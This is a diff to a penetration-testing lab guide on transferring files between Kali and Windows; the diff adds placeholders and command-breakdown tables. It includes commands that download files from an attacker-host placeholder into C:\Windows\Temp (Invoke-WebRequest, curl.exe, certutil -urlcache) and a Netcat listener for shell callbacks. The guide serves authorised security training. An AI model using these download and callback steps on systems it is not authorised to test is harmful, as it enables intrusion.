@@ -4,6 +4,8 @@
 
 Transfer authorised assessment tools or files between Kali and Windows, verify integrity, and understand the difference between a listening service, a successful transfer and an interactive shell.
 
+> **Command format:** Replace values written as `__LIKE_THIS__` with the matching target or lab value. See the [Command and Placeholder Style Guide](../COMMAND-STYLE.md) for placeholder names, comments and command breakdowns.
+
 ## 1. Before transferring
 
 Confirm:
@@ -21,16 +23,36 @@ Use ip -br addr or ip route get TARGET on Kali to identify the interface/address
 From the directory containing the file:
 
 ~~~bash
+# Start a simple HTTP server for file downloads.
 python3 -m http.server 8000 --bind 0.0.0.0
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `python3` | Command/tool | Starts Python 3. |
+| `-m` | Flag/option | python: runs a module as a script. |
+| `--bind` | Flag/option | Python http.server: sets the local interface/address the server listens on. |
+
 
 This serves files for download; the standard Python HTTP server does not provide an upload endpoint.
 
 Verify the local server first:
 
 ~~~bash
-curl -I http://127.0.0.1:8000/FILENAME
+# Send an HTTP request or download the requested file.
+curl -I http://127.0.0.1:8000/__FILE_NAME__
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `curl` | Command/tool | Transfers data using a URL, including HTTP/HTTPS requests. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+| `-I` | Flag/option | curl: sends a HEAD request and retrieves headers only, not the response body. |
+
 
 A HEAD response tests headers only. It does not download the body. Watch the server log for a request from the target.
 
@@ -39,20 +61,58 @@ A HEAD response tests headers only. It does not download the body. Watch the ser
 PowerShell:
 
 ~~~powershell
-Invoke-WebRequest -Uri 'http://ATTACKER_IP:8000/FILENAME' -OutFile 'C:\Windows\Temp\FILENAME'
+# Download the requested file over HTTP/HTTPS.
+Invoke-WebRequest -Uri 'http://__ATTACKER_IP__:8000/__FILE_NAME__' -OutFile 'C:\Windows\Temp\__FILE_NAME__'
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `Invoke-WebRequest` | Command/tool | PowerShell cmdlet that sends an HTTP/HTTPS request. |
+| `__ATTACKER_IP__` | Placeholder | Kali/VPN IP address reachable from the target. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+| `-Uri` | Flag/option | Invoke-WebRequest: sets the URL to request. |
+| `-OutFile` | Flag/option | Invoke-WebRequest: saves the response body to the specified file. |
+
 
 Windows curl:
 
 ~~~cmd
-curl.exe --fail --show-error --location --output C:\Windows\Temp\FILENAME http://ATTACKER_IP:8000/FILENAME
+REM Send an HTTP request or download the requested file.
+curl.exe --fail --show-error --location --output C:\Windows\Temp\__FILE_NAME__ http://__ATTACKER_IP__:8000/__FILE_NAME__
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `curl.exe` | Command/tool | Windows curl client for transferring data using a URL. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+| `__ATTACKER_IP__` | Placeholder | Kali/VPN IP address reachable from the target. |
+| `--fail` | Flag/option | curl: returns an error for HTTP error status codes. |
+| `--show-error` | Flag/option | curl: displays an error message when a request fails. |
+| `--location` | Flag/option | curl: follows HTTP redirects. |
+| `--output` | Flag/option | curl: saves the response body to the specified file. |
+
 
 Certutil:
 
 ~~~cmd
-certutil.exe -urlcache -split -f http://ATTACKER_IP:8000/FILENAME C:\Windows\Temp\FILENAME
+REM Use certutil to download a file or calculate its hash.
+certutil.exe -urlcache -split -f http://__ATTACKER_IP__:8000/__FILE_NAME__ C:\Windows\Temp\__FILE_NAME__
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `certutil.exe` | Command/tool | Windows certificate utility that also supports certain file-download and file-hash operations. |
+| `__ATTACKER_IP__` | Placeholder | Kali/VPN IP address reachable from the target. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+| `-split` | Flag/option | certutil: splits a retrieved file into parts where needed. |
+| `-f` | Flag/option | certutil: forces the operation to overwrite an existing cached entry or output where supported. |
+
 
 Certutil syntax and availability vary by Windows version and policy. Do not interpret a generic completion message as proof that the intended file exists.
 
@@ -61,15 +121,35 @@ Certutil syntax and availability vary by Windows version and policy. Do not inte
 On Windows:
 
 ~~~cmd
-dir C:\Windows\Temp\FILENAME
-certutil.exe -hashfile C:\Windows\Temp\FILENAME SHA256
+REM Check whether the downloaded file exists at the expected path.
+dir C:\Windows\Temp\__FILE_NAME__
+REM Use certutil to download a file or calculate its hash.
+certutil.exe -hashfile C:\Windows\Temp\__FILE_NAME__ SHA256
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `dir` | Command/tool | Lists files and directories. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+| `certutil.exe` | Command/tool | Windows certificate utility that also supports certain file-download and file-hash operations. |
+
 
 On Kali:
 
 ~~~bash
-sha256sum FILENAME
+# Calculate the file's SHA-256 hash.
+sha256sum __FILE_NAME__
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `sha256sum` | Command/tool | Calculates a SHA-256 hash so file integrity can be checked. |
+| `__FILE_NAME__` | Placeholder | Name of the file. |
+
 
 Compare hashes. An HTTP 200 response confirms that the server returned a successful response, not that the client saved the complete file to the intended path.
 
@@ -109,8 +189,16 @@ For a lab callback:
 On Kali, a common Netcat listener format is:
 
 ~~~bash
+# Start a Netcat listener on the selected port.
 nc -lvnp 4444
 ~~~
+
+**Command breakdown**
+
+| Part | Type | Meaning |
+|---|---|---|
+| `nc` | Command/tool | Netcat. Opens network connections or listens for incoming connections. |
+
 
 The target callback address must be the attack-host VPN address reachable from the target, not necessarily the Wi-Fi/LAN address or 127.0.0.1.
 
